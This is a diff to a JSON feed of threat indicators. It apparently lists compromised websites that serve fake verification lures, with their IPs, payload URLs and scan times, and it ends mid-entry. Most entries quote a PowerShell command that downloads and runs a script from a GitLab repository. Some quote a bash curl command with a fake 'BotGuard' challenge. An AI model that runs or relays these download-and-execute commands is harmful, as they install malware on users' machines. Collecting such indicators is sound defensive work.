@@ -1,5 +1,1101 @@
 [
   {
+    "UrlDomain": "feonn.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "119.18.54.50"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56kd0b03u00oml2ml9raqj",
+    "ScannedAt": "2026-12-01T20:59:45.569000+00:00"
+  },
+  {
+    "UrlDomain": "ashercollegenow.com",
+    "DeliveryUrl": [
+      "4kfoesia.ask-the-rehabber.com"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "141.193.213.20"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '4kfoesia[.]ask-the-rehabber[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx56jm6603s00oml9dyos995",
+    "ScannedAt": "2026-12-01T20:59:10.791000+00:00"
+  },
+  {
+    "UrlDomain": "dozeindustrie.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "162.240.45.157"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56jijq03rq0oml46bvcst6",
+    "ScannedAt": "2026-12-01T20:59:06.075000+00:00"
+  },
+  {
+    "UrlDomain": "sixtwofourhotel.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "217.154.186.30"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56j1if03ps0omlzoyzgymq",
+    "ScannedAt": "2026-12-01T20:58:43.934000+00:00"
+  },
+  {
+    "UrlDomain": "cstedp.com",
+    "DeliveryUrl": [
+      "cloud-safe.click"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "162.241.2.248"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56if1n03p40omlv646a8z7",
+    "ScannedAt": "2026-12-01T20:58:14.878000+00:00"
+  },
+  {
+    "UrlDomain": "exhalepsychology.org",
+    "DeliveryUrl": [
+      "hzimaykk.ask-the-rehabber.com"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "46.250.245.4"
+    ],
+    "Related": [],
+    "Payload": "/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hzimaykk[.]ask-the-rehabber[.]com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx56ib3303oo0omlc9fmq57d",
+    "ScannedAt": "2026-12-01T20:58:09.697000+00:00"
+  },
+  {
+    "UrlDomain": "fukakusago.site",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "162.144.15.77"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56i6kr03nx0omlbb3pmelz",
+    "ScannedAt": "2026-12-01T20:58:03.866000+00:00"
+  },
+  {
+    "UrlDomain": "etssanounali.dz",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "213.179.181.8"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56hwqk03mh0omll8za5wh2",
+    "ScannedAt": "2026-12-01T20:57:51.056000+00:00"
+  },
+  {
+    "UrlDomain": "zpravycz.cz",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "83.167.244.207"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56hn3903ll0omlaammyjmm",
+    "ScannedAt": "2026-12-01T20:57:38.655000+00:00"
+  },
+  {
+    "UrlDomain": "organizacaocampovale.com.br",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "69.49.241.124"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56hag903jp0omlg2pwo0ng",
+    "ScannedAt": "2026-12-01T20:57:22.191000+00:00"
+  },
+  {
+    "UrlDomain": "revealedd.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56gwlf03ix0omlmgh8yluc",
+    "ScannedAt": "2026-12-01T20:57:04.325000+00:00"
+  },
+  {
+    "UrlDomain": "tonapista.org.br",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "192.185.211.127"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56gh8403i50oml8r7xh6nn",
+    "ScannedAt": "2026-12-01T20:56:44.413000+00:00"
+  },
+  {
+    "UrlDomain": "abimmobilier.sn",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "146.59.209.152"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56g2p403gi0omli8zy4j20",
+    "ScannedAt": "2026-12-01T20:56:25.558000+00:00"
+  },
+  {
+    "UrlDomain": "orangehealthinsurance.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "203.161.63.60"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56fwmq03ez0omljthzfw7o",
+    "ScannedAt": "2026-12-01T20:56:17.678000+00:00"
+  },
+  {
+    "UrlDomain": "trasformazionedonna.it",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "82.98.177.13"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56fetc03e80omlkezd5rac",
+    "ScannedAt": "2026-12-01T20:55:54.603000+00:00"
+  },
+  {
+    "UrlDomain": "ff24.in",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "51.158.156.9"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56f3ot03dh0omlxxqg58b3",
+    "ScannedAt": "2026-12-01T20:55:40.181000+00:00"
+  },
+  {
+    "UrlDomain": "carnosidadhouston.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "192.254.188.210"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56en4r03cn0oml3yca9wjw",
+    "ScannedAt": "2026-12-01T20:55:18.682000+00:00"
+  },
+  {
+    "UrlDomain": "pizzingafun.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "23.95.185.52"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56ejkr03a50omllfs8e70h",
+    "ScannedAt": "2026-12-01T20:55:14.110000+00:00"
+  },
+  {
+    "UrlDomain": "caicedoimportadora.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "45.177.125.132"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56ehn8039u0omlh99igrya",
+    "ScannedAt": "2026-12-01T20:55:11.522000+00:00"
+  },
+  {
+    "UrlDomain": "possicon.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "159.89.37.57"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56ehdf039t0oml4mu3yj7e",
+    "ScannedAt": "2026-12-01T20:55:10.236000+00:00"
+  },
+  {
+    "UrlDomain": "asti.dj",
+    "DeliveryUrl": [
+      "mc.yandex.ru"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "213.160.71.14"
+    ],
+    "Related": [
+      {
+        "Value": "https://mc.yandex.ru/metrika/tag.js",
+        "Type": "Reference"
+      },
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56dsb1037s0omlddy7vl15",
+    "ScannedAt": "2026-12-01T20:54:38.743000+00:00"
+  },
+  {
+    "UrlDomain": "donshin.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "173.249.50.33"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56doll036t0omluineoqka",
+    "ScannedAt": "2026-12-01T20:54:33.955000+00:00"
+  },
+  {
+    "UrlDomain": "wrapx.no",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "104.37.38.92"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56dk8v03630oml3amk4naf",
+    "ScannedAt": "2026-12-01T20:54:28.341000+00:00"
+  },
+  {
+    "UrlDomain": "bodyacademy.com.br",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "50.116.87.244"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56dfsq03580omln08gvgh1",
+    "ScannedAt": "2026-12-01T20:54:22.593000+00:00"
+  },
+  {
+    "UrlDomain": "pendemic.ie",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "78.153.210.4"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56d50c034d0oml4avlbzu8",
+    "ScannedAt": "2026-12-01T20:54:08.582000+00:00"
+  },
+  {
+    "UrlDomain": "www.fire-stme.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "5.135.23.164"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56ct87032t0omljhmt597r",
+    "ScannedAt": "2026-12-01T20:53:53.282000+00:00"
+  },
+  {
+    "UrlDomain": "vitspk.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "95.111.239.188"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56cpme031y0oml83395us2",
+    "ScannedAt": "2026-12-01T20:53:48.673000+00:00"
+  },
+  {
+    "UrlDomain": "www.rafaelisince1770.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "89.46.109.51"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56cgko03070oml4hzczgfg",
+    "ScannedAt": "2026-12-01T20:53:36.913000+00:00"
+  },
+  {
+    "UrlDomain": "carolecorti.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "193.203.239.69"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56cf9p03040omlvyifgj5v",
+    "ScannedAt": "2026-12-01T20:53:34.582000+00:00"
+  },
+  {
+    "UrlDomain": "shopcity.com.ng",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "91.124.130.18"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56c95q02xd0omlpblyorh2",
+    "ScannedAt": "2026-12-01T20:53:27.271000+00:00"
+  },
+  {
+    "UrlDomain": "www.centromedicosancristobal.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148",
+      "https://platform.twitter.com/jot.html"
+    ],
+    "IP": [
+      "93.114.157.251"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56bvli02td0omlypegk7wl",
+    "ScannedAt": "2026-12-01T20:53:09.715000+00:00"
+  },
+  {
+    "UrlDomain": "bromelaintrick.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "108.167.132.145"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56bvaa02tb0oml03bl1pd1",
+    "ScannedAt": "2026-12-01T20:53:08.129000+00:00"
+  },
+  {
+    "UrlDomain": "souaclean.fr",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "146.59.209.152"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "ReportId": "cmx56bfl202rl0omlnqenlxf6",
+    "ScannedAt": "2026-12-01T20:52:48.896000+00:00"
+  },
+  {
+    "UrlDomain": "sunwinzez.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
+    "ResolvedDownloadUrl": [
